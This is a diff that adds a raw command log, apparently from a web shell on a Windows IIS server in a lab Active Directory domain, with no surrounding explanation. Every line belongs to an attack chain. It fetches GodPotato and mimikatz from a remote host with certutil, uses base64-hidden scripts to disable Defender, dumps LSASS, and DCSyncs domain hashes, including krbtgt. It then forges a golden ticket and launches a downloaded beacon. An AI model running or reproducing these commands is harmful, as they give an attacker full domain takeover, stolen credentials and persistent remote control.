@@ -1,0 +1,30 @@
+/pub/sh.aspx
+whoami
+certutil -urlcache -f http://10.10.0.2:8000/GodPotato.exe C:\inetpub\NexusPortal\pub\gp.exe
+C:\Windows\SysWOW64\cmd.exe /c C:\inetpub\NexusPortal\pub\gp.exe -cmd "cmd /c whoami"
+certutil -urlcache -f http://10.10.0.2:8081/GodPotato.exe C:\Users\Public\gp2.exe
+dir C:\Users\Public\gp2.exe
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c whoami"
+powershell -nop -c "[IO.File]::WriteAllBytes('C:\inetpub\NexusPortal\pub\dis.ps1',[Convert]::FromBase64String('JEVycm9yQWN0aW9uUHJlZmVyZW5jZT0nU2lsZW50bHlDb250aW51ZScKJG09J1NldC1NcFByZWZlcmVuY2UnCiYgJG0gLURpc2FibGVSZWFsdGltZU1vbml0b3JpbmcgJHRydWUKJiAkbSAtRGlzYWJsZUJlaGF2aW9yTW9uaXRvcmluZyAkdHJ1ZQomICRtIC1EaXNhYmxlSU9BVlByb3RlY3Rpb24gJHRydWUKJiAkbSAtRGlzYWJsZVNjcmlwdFNjYW5uaW5nICR0cnVlCg=='))"
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c powershell -nop -w hidden -f C:\inetpub\NexusPortal\pub\dis.ps1"
+powershell -nop -c "(Get-MpComputerStatus).RealTimeProtectionEnabled"
+powershell -nop -c "[IO.File]::WriteAllBytes('C:\inetpub\NexusPortal\pub\d.bat',[Convert]::FromBase64String('QGVjaG8gb2ZmCmZvciAvZiAidG9rZW5zPTIiICUlYSBpbiAoJ3Rhc2tsaXN0IC9maSAiaW1hZ2VuYW1lIGVxIGxzYXNzLmV4ZSIgL25oJykgZG8gc2V0IExQSUQ9JSVhCnJ1bmRsbDMyIEM6XFdpbmRvd3NcU3lzdGVtMzJcY29tc3Zjcy5kbGwsIE1pbmlEdW1wICVMUElEJSBDOlxpbmV0cHViXE5leHVzUG9ydGFsXHB1Ylxsc2Fzcy5kbXAgZnVsbAo='))"
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c C:\inetpub\NexusPortal\pub\d.bat"
+dir C:\inetpub\NexusPortal\pub\lsass.dmp
+copy /Y C:\inetpub\NexusPortal\pub\lsass.dmp C:\inetpub\NexusPortal\pub\lsass.txt
+dir C:\inetpub\NexusPortal\pub\lsass.txt
+certutil -urlcache -f http://10.10.0.2:8081/mimi/x64/mimikatz.exe C:\inetpub\NexusPortal\pub\m.exe
+dir C:\inetpub\NexusPortal\pub\m.exe
+powershell -nop -c "[IO.File]::WriteAllBytes('C:\inetpub\NexusPortal\pub\k.bat',[Convert]::FromBase64String('QGVjaG8gb2ZmCkM6XGluZXRwdWJcTmV4dXNQb3J0YWxccHViXG0uZXhlICJwcml2aWxlZ2U6OmRlYnVnIiAibHNhZHVtcDo6c2VjcmV0cyIgImxzYWR1bXA6OmNhY2hlIiAiZXhpdCIgPiBDOlxpbmV0cHViXE5leHVzUG9ydGFsXHB1YlxzZWNyZXRzLnR4dCAyPiYxCg=='))"
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c C:\inetpub\NexusPortal\pub\k.bat"
+powershell -nop -c "[IO.File]::WriteAllBytes('C:\inetpub\NexusPortal\pub\krbtgt.bat',[Convert]::FromBase64String('QGVjaG8gb2ZmCkM6XGluZXRwdWJcTmV4dXNQb3J0YWxccHViXG0uZXhlICJ0b2tlbjo6ZWxldmF0ZSAvZG9tYWluOkFEIC91c2VyOkFkbWluaXN0cmF0b3IiICJsc2FkdW1wOjpkY3N5bmMgL2RvbWFpbjphZC5sYWIudGVzdCAvdXNlcjprcmJ0Z3QgL2RjOkFELURDMDEuYWQubGFiLnRlc3QiICJleGl0IiA+IEM6XGluZXRwdWJcTmV4dXNQb3J0YWxccHViXGtyYnRndC50eHQgMj4mMQo='))"
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c C:\inetpub\NexusPortal\pub\krbtgt.bat"
+powershell -nop -c "[IO.File]::WriteAllBytes('C:\inetpub\NexusPortal\pub\admin.bat',[Convert]::FromBase64String('QGVjaG8gb2ZmCkM6XGluZXRwdWJcTmV4dXNQb3J0YWxccHViXG0uZXhlICJ0b2tlbjo6ZWxldmF0ZSAvZG9tYWluOkFEIC91c2VyOkFkbWluaXN0cmF0b3IiICJsc2FkdW1wOjpkY3N5bmMgL2RvbWFpbjphZC5sYWIudGVzdCAvdXNlcjpBZG1pbmlzdHJhdG9yIC9kYzpBRC1EQzAxLmFkLmxhYi50ZXN0IiAiZXhpdCIgPiBDOlxpbmV0cHViXE5leHVzUG9ydGFsXHB1YlxkYzYudHh0IDI+JjEK'))"
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c C:\inetpub\NexusPortal\pub\admin.bat"
+powershell -nop -c "[IO.File]::WriteAllBytes('C:\inetpub\NexusPortal\pub\all.bat',[Convert]::FromBase64String('QGVjaG8gb2ZmCkM6XGluZXRwdWJcTmV4dXNQb3J0YWxccHViXG0uZXhlICJ0b2tlbjo6ZWxldmF0ZSAvZG9tYWluOkFEIC91c2VyOkFkbWluaXN0cmF0b3IiICJsc2FkdW1wOjpkY3N5bmMgL2RvbWFpbjphZC5sYWIudGVzdCAvYWxsIC9kYzpBRC1EQzAxLmFkLmxhYi50ZXN0IiAiZXhpdCIgPiBDOlxpbmV0cHViXE5leHVzUG9ydGFsXHB1YlxhbGxkdW1wLnR4dCAyPiYxCg=='))"
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c C:\inetpub\NexusPortal\pub\all.bat"
+powershell -nop -c "[IO.File]::WriteAllBytes('C:\inetpub\NexusPortal\pub\golden.bat',[Convert]::FromBase64String('QGVjaG8gb2ZmCkM6XGluZXRwdWJcTmV4dXNQb3J0YWxccHViXG0uZXhlICJrZXJiZXJvczo6Z29sZGVuIC91c2VyOmZha2VhZG1pbiAvZG9tYWluOmFkLmxhYi50ZXN0IC9zaWQ6Uy0xLTUtMjEtNDE2NzcyMTM2MC0yMTI5OTYwMzA2LTEyNTk2MDk3NzUgL2tyYnRndDpjNDBjMzIxN2FlMTVlNDhmYTEzMjBjZTk5MDUyNWZkYyAvZ3JvdXBzOjUxMiAvcHR0IiAia2VyYmVyb3M6Omxpc3QiICJleGl0IiA+IEM6XGluZXRwdWJcTmV4dXNQb3J0YWxccHViXGd0LnR4dCAyPiYxCg=='))"
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c C:\inetpub\NexusPortal\pub\golden.bat"
+certutil -urlcache -f http://10.10.0.2:8081/beacon.exe C:\inetpub\NexusPortal\pub\beacon.exe
+dir C:\inetpub\NexusPortal\pub\beacon.exe
+C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\gp2.exe -cmd "cmd /c start /b C:\inetpub\NexusPortal\pub\beacon.exe"
